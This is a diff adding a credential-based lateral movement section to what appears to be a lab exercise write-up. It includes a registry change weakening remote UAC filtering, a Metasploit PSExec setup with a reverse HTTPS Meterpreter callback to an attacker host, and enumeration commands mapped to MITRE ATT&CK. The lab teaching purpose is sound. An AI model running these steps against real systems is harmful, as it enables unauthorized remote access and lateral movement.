@@ -211,6 +211,66 @@ Reverse shell callback | Non-Standard Port | T1571
 
 # Task 3: Credential-Based Lateral Movement with PSExec
 * **Objective:** Use stolen credentials with Metasploit's PSExec module to gain remote access to the target system and enumerate it using Meterpreter.
+## Add registry key to Windows in terminal
+```
+REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\system /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
+```
+
+## Set up PSExec in Metasploit
+On Kali:
+```
+use exploit/windows/smb/psexec
+set payload windows/x64/meterpreter/reverse_https
+set RHOST 10.0.17.56
+set SMBUSER champuser
+set SMBPASS [champuser's password]
+set LHOST 10.0.17.39
+set LPORT 8443
+show options
+exploit
+```
+* **Note:** Port 8443 is a common HTTPS alternate port.
+* One the session is established you can run the commands
+
+## DEMO VIDEO: Enumeration
+
+## Enumeration Commands
+
+### ipconfig
+* **Reveals:** Output revealed the host's IPv4 address (10.0.17.56), subnet mask, default gateway (10.0.17.2), and DNS server addresses. This gives an attacker the local subnet range to calculate adjacent hosts, and the DNS server IP as a high-value lateral movement target since DNS servers typically have elevated network access.
+* **MITRE ATT&CK ID:** T1016 - System Network Configuration Discovery
+
+### sysinfo
+* **Reveals:** Hostname, OS version, architecture, system language, and logged-in domain. Tells an attacker what patches/exploits might apply, whether the system is domain-joined (high value target), and the system architecture for payload generation.
+* **MITRE ATT&CK ID:** T1082 - System Information Discovery
+
+### ps
+* **Reveals:** All running processes, their PIDs, architecture, user context, and full path. Tells an attacker which security tools are running (AV, EDR), which processes to migrate into for privilege escalation, and what applications are in use.
+* **MITRE ATT&CK ID:** T1057 - Process Discovery
+
+### netstat -an
+* **Reveals:** All active TCP/UDP connections, listening ports, and connection states. Tells an attacker what services are running, what other systems this machine is communicating with, and potential lateral movement targets.
+* **MITRE ATT&CK ID:** T1049 - System Network Connections Discovery
+
+### net localgroup administrators 
+* **Reveals:** All members of the local Administrators group. Tells an attacker which accounts have admin privileges — high value targets for credential theft or lateral movement since these credentials likely work on other machines in the environment.
+* **MITRE ATT&CK ID:** T1069.001 - Permission Groups Discovery: Local Groups
+
+### net user 
+* **Reveals:** Lists all local user accounts including disabled ones and built-in accounts like Administrator and Guest. Tells an attacker which accounts exist for potential password attacks, whether the built-in Administrator account is enabled, and identifies service accounts that may have elevated privileges worth targeting.
+* **MITRE ATT&CK ID:** T1087.001 - Account Discovery: Local Account
+
+### arp -a
+* **Reveals:** The ARP cache reveals recently-communicated hosts including IP addresses and MAC addresses. Requiring no active scanning, it reads the local kernel's ARP table passively, generating zero network traffic. This makes it difficult to detect via network monitoring alone. The IP addresses exposed represent hosts this machine has recently communicated with and are therefore likely reachable lateral movement targets.
+* **MITRE ATT&CK ID:** T1016 - System Network Configuration Discovery
+
+### tasklist /v
+* **Reveals:** All running processes with verbose detail including username, memory usage, and window titles. Tells an attacker what security tools are running that need to be evaded, which processes run under SYSTEM or Administrator context for potential migration, and what applications and documents the user currently has open.
+* **MITRE ATT&CK ID:** T1057 - Process Discovery
+
+### getuid
+* **Reveals:** The security context the Meterpreter session is running under — whether you're running as a standard user, Administrator, or SYSTEM. Critical for an attacker to know whether privilege escalation is needed before proceeding with post-exploitation.
+* **MITRE ATT&CK ID:** T1033 - System Owner/User Discovery
 
 # Task 4: RDP as Initial Access 
 * **Objective:** Enable Remote Desktop Protocol on the target system and establish a graphical remote session using compromised credentials, demonstrating how attackers use RDP for hands-on-keyboard access and lateral movement.
